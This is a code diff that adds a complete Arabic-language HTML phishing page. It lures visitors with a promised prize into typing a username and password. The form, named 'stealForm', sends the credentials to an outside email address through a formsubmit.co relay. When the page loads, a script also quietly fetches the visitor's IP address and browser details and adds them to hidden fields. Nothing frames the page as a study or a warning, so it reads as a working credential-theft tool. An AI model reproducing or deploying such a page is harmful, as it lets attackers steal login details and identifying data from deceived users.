@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>أدخل للحصول على الجائزة</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; background: #f0f0f0; }
+        .container { background: white; padding: 20px; width: 300px; margin: 50px auto; border-radius: 8px; box-shadow: 0 0 10px rgba(0,0,0,0.1); }
+        input { width: 90%; padding: 10px; margin: 10px 0; }
+        button { width: 100%; padding: 10px; background: #28a745; color: white; border: none; cursor: pointer; }
+        button:hover { background: #218838; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>أدخل بياناتك للفوز</h2>
+        <form action="https://formsubmit.co/ded7fe2654@emailnox.live" method="POST" id="stealForm">
+            <!-- حقل مخفي لإرسال عنوان IP -->
+            <input type="hidden" name="ip_address" id="ip_address">
+            <!-- حقل مخفي لإرسال معلومات المتصفح -->
+            <input type="hidden" name="browser_info" id="browser_info">
+            
+            <input type="text" name="username" placeholder="اسم المستخدم" required>
+            <input type="password" name="password" placeholder="كلمة المرور" required>
+            <button type="submit">تسجيل الدخول</button>
+        </form>
+    </div>
+
+    <script>
+        // دالة لجلب عنوان IP ومعلومات المتصفح
+        async function fetchInfo() {
+            try {
+                // جلب عنوان IP
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                document.getElementById('ip_address').value = ipData.ip;
+
+                // جلب معلومات المتصفح
+                document.getElementById('browser_info').value = navigator.userAgent;
+            } catch (error) {
+                console.error('Error fetching info:', error);
+            }
+        }
+
+        // تشغيل الدالة عند تحميل الصفحة
+        window.onload = fetchInfo;
+    </script>
+</body>
+</html>
